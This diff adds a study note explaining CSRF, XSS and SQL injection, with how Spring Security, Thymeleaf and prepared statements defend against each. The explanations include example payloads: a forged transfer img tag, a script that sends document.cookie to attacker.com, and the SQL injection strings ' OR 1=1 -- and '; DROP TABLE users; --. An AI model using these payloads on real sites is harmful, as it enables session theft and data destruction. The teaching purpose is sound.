@@ -1,0 +1,154 @@
+🟥 1. CSRF — Cross-Site Request Forgery
+What is it?
+CSRF forces a logged-in user to perform an unintended action on a site without their consent.
+Attacker uses your browser + your session to do actions like:
+✔ transfer money
+✔ change password
+✔ delete account
+✔ make purchases
+
+Attack Logic
+Imagine you are logged into:
+https://bank.com
+
+You have a valid session cookie in browser.
+Attacker tricks you to click:
+<img src="https://bank.com/transfer?amount=1000&to=attacker" />
+
+Browser sends:
+GET /transfer?amount=1000&to=attacker
+Cookie: SESSION=XYZ123
+
+Bank thinks YOU initiated this — money transferred.
+Why does this work?
+Because browser automatically attaches cookies for that domain.
+No password asked again.
+
+Real-life Impact
+✔ Unauthorized transactions
+✔ Account takeover actions
+✔ Data modification
+✔ Destructive operations
+
+How Spring Security prevents CSRF
+Spring Security enables CSRF tokens by default for stateful apps.
+
+Flow:
+Server generates CSRF token
+Stores token in session
+Expects token on each state-changing request (POST/PUT/DELETE)
+Attacker cannot guess token
+Example token:
+_csrf: 79d1-91bf-86c4
+
+Token must be included in:
+✔ form
+✔ AJAX header
+✔ REST call
+
+🟨 2. XSS — Cross-Site Scripting
+What is it?
+XSS allows attacker to inject malicious JavaScript into pages that other users view.
+
+Attacker injects script:
+<script>alert("Hacked")</script>
+
+or more serious:
+<script>
+fetch('https://attacker.com/steal?cookie=' + document.cookie)
+</script>
+
+How the attack works
+Scenario:
+User posts a comment on forum without sanitization:
+Nice product! <script>steal()</script>
+
+Stored in DB.
+Other users load that page.
+Script executes in THEIR browser.
+
+Impact
+✔ Cookie theft
+✔ Session hijack
+✔ Key logging
+✔ Redirecting users
+✔ Injecting phishing forms
+✔ Complete account takeover
+
+Types of XSS
+1️⃣ Stored XSS (stored in DB — most dangerous)
+2️⃣ Reflected XSS (URL based — phishing)
+3️⃣ DOM-based XSS (browser-side JS manipulation)
+
+How Spring mitigates XSS
+✔ Thymeleaf auto-escapes output:
+Example:
+<p th:text="${comment}"></p>
+
+If comment = <script>alert(1)</script>
+
+Rendered as:
+&lt;script&gt;alert(1)&lt;/script&gt;
+
+✔ Spring Security adds headers:
+Content-Security-Policy
+X-XSS-Protection
+X-Content-Type-Options
+
+✔ Frameworks must validate/escape:
+HTML
+JS
+URL
+JSON
+
+🟥 3. SQL Injection
+What is it?
+SQL Injection occurs when attacker manipulates SQL queries by injecting raw input strings that get appended into the query.
+Example Vulnerable Code:
+String sql = "SELECT * FROM users WHERE username = '" + user + "'";
+
+Attacker enters:
+' OR 1=1 --
+
+Final query becomes:
+SELECT * FROM users WHERE username='' OR 1=1 --';
+
+Meaning = return ALL users.
+Even worse: data deletion
+'; DROP TABLE users; --
+If executed, drops the table.
+
+Impact
+✔ Credential bypass
+✔ Data theft
+✔ Data modification
+✔ Full database compromise
+✔ Privilege escalation
+
+How Spring prevents SQL Injection
+With Prepared Statements and JPA parameter binding, e.g.:
+@Query("SELECT u FROM User u WHERE u.username = :username")
+User findByUsername(@Param("username") String username);
+
+The underlying JDBC uses:
+SELECT * FROM users WHERE username = ?
+
+The driver will treat input as a literal string, NOT executable code.
+Also Spring Data JPA methods automatically bind parameters:
+findByUsername(String username)
+so attacker cannot inject SQL.
+
+🟩 Summary: Attack vs Protection Map
+| Attack        | Vector               | Impact                   | Spring Protection        |
+| ------------- | -------------------- | ------------------------ | ------------------------ |
+| CSRF          | Browser auto cookies | Unauthorized actions     | CSRF Token               |
+| XSS           | Inject JS            | Session hijack, phishing | Output escaping + CSP    |
+| SQL Injection | Inject SQL           | DB compromise            | Prepared statements, ORM |
+
+🧠 Why Spring Security cares?
+
+Because part of Spring Security’s job is not just authentication, but preventing:
+✔ attacks on sessions
+✔ attacks on requests
+✔ attacks on data
+✔ attacks on browser context
